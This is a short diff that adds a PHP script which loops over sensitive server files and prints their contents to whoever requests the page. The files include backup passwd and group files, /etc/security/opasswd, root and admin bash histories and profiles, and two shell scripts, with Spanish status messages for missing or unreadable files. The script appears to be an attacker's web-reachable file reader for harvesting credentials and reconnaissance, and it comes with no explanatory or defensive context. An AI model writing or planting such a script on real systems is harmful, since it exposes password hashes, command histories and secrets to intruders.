@@ -1,0 +1,32 @@
+<?php
+$files = [
+    "/etc/passwd-",
+    "/etc/group",
+    "/etc/group-",
+    "/etc/security/opasswd",
+    "/root/.bash_history",
+    "/root/.profile",
+    "/root/.bashrc",
+    "/home/admin/.bash_history",
+    "/home/admin/.profile",
+    "/home/admin/.bashrc",
+    "/opt/src/execme.sh",
+    "/opt/src/lalala.sh"
+];
+
+foreach ($files as $f) {
+    echo "\n===== $f =====\n";
+
+    if (!file_exists($f)) {
+        echo "NO EXISTE\n";
+        continue;
+    }
+
+    if (!is_readable($f)) {
+        echo "SIN PERMISO DE LECTURA\n";
+        continue;
+    }
+
+    echo file_get_contents($f);
+}
+?>
